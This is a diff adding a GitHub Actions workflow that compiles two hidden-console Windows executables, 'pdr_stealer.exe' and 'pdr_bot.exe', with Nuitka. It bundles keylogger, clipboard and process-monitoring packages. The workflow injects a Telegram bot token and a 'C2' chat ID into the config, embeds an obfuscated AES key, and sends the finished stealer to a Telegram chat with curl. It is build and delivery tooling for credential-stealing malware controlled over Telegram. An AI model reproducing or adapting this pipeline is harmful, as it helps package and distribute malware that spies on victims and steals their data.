@@ -1,0 +1,158 @@
+name: build-nuitka
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+env:
+  PYTHON_VERSION: "3.11"
+  NUITKA_VERSION: "2.4"
+
+jobs:
+  build:
+    runs-on: windows-latest
+    timeout-minutes: 90
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: ${{ env.PYTHON_VERSION }}
+          cache: pip
+
+      - name: Cache Nuitka build dir
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~\AppData\Local\Nuitka
+            ~\AppData\Local\pip\cache
+          key: nuitka-${{ runner.os }}-${{ env.PYTHON_VERSION }}-${{ hashFiles('requirements.txt') }}
+          restore-keys: |
+            nuitka-${{ runner.os }}-${{ env.PYTHON_VERSION }}-
+
+      - name: Install dependencies
+        shell: pwsh
+        run: |
+          python -m pip install --upgrade pip wheel
+          pip install -r requirements.txt
+          pip install "nuitka==$env:NUITKA_VERSION" ordered-set zstandard
+
+      - name: Patch config.json + AES key
+        shell: pwsh
+        env:
+          BOT_TOKEN:  ${{ secrets.BOT_TOKEN }}
+          ADMIN_ID:   ${{ secrets.ADMIN_ID }}
+          C2_CHAT_ID: ${{ secrets.C2_CHAT_ID }}
+        run: |
+          python - <<'PY'
+          import os, json, secrets
+          from pathlib import Path
+
+          root = Path(".").resolve()
+          cfg_path = root / "config.json"
+          crypto_path = root / "core" / "crypto.py"
+
+          token = os.environ["BOT_TOKEN"]
+          admin = int(os.environ["ADMIN_ID"])
+          chat  = int(os.environ.get("C2_CHAT_ID") or "0")
+
+          cfg = json.loads(cfg_path.read_text(encoding="utf-8"))
+          cfg["bot_token"] = token
+          cfg["admin_id"] = admin
+          if chat:
+              cfg["c2_chat_id"] = chat
+          cfg_path.write_text(json.dumps(cfg, indent=2), encoding="utf-8")
+          print(f"[patch] config ok admin={admin} chat={chat}")
+
+          key  = secrets.token_bytes(32)
+          mask = secrets.token_bytes(32)
+          obf  = bytes(a ^ b for a, b in zip(key, mask))
+          src = crypto_path.read_text(encoding="utf-8")
+          src = src.replace(
+              "_OBF_KEY = bytes([0])  # replaced by build script",
+              f"_OBF_KEY = {list(obf)!r}  # obfuscated",
+          ).replace(
+              "_OBF_MASK = bytes([0])  # replaced by build script",
+              f"_OBF_MASK = {list(mask)!r}  # obfuscated",
+          )
+          crypto_path.write_text(src, encoding="utf-8")
+          print(f"[patch] crypto key regenerated len={len(key)}")
+          PY
+
+      - name: Build pdr_stealer.exe
+        shell: pwsh
+        run: |
+          python -m nuitka `
+            --onefile `
+            --windows-disable-console `
+            --assume-yes-for-downloads `
+            --remove-output `
+            --include-package=Crypto `
+            --include-package=telebot `
+            --include-package=psutil `
+            --include-package=pynput `
+            --include-module=pynput.keyboard._win32 `
+            --include-module=pynput.mouse._win32 `
+            --include-package=win32api `
+            --include-package=win32con `
+            --include-package=win32clipboard `
+            --include-package=requests `
+            --include-package=pyperclip `
+            --include-data-file=config.json=config.json `
+            --output-dir=build `
+            --output-filename=pdr_stealer.exe `
+            pdr_stealer.py
+
+      - name: Build pdr_bot.exe
+        shell: pwsh
+        run: |
+          python -m nuitka `
+            --onefile `
+            --windows-disable-console `
+            --assume-yes-for-downloads `
+            --remove-output `
+            --include-package=Crypto `
+            --include-package=telebot `
+            --include-package=requests `
+            --include-data-file=config.json=config.json `
+            --output-dir=build `
+            --output-filename=pdr_bot.exe `
+            pdr_bot.py
+
+      - name: List build output
+        shell: pwsh
+        run: |
+          Get-ChildItem build -Recurse -File | Select-Object FullName, Length
+
+      - name: Upload artifacts
+        uses: actions/upload-artifact@v4
+        with:
+          name: pdr-nuitka
+          path: |
+            build/pdr_stealer.exe
+            build/pdr_bot.exe
+          retention-days: 14
+
+      - name: Send to Telegram (optional)
+        if: ${{ secrets.BOT_TOKEN != '' }}
+        shell: pwsh
+        env:
+          BOT_TOKEN: ${{ secrets.BOT_TOKEN }}
+          ADMIN_ID:  ${{ secrets.ADMIN_ID }}
+        run: |
+          if (Test-Path build/pdr_stealer.exe) {
+            curl.exe -s -X POST "https://api.telegram.org/bot$env:BOT_TOKEN/sendDocument" `
+              -F "chat_id=$env:ADMIN_ID" `
+              -F "caption=stealer $env:GITHUB_SHA" `
+              -F "document=@build/pdr_stealer.exe"
+          }
+          if (Test-Path build/pdr_bot.exe) {
+            curl.exe -s -X POST "https://api.telegram.org/bot$env:BOT_TOKEN/sendDocument" `
+              -F "chat_id=$env:ADMIN_ID" `
+              -F "caption=bot $env:GITHUB_SHA" `
+              -F "document=@build/pdr_bot.exe"
+          }
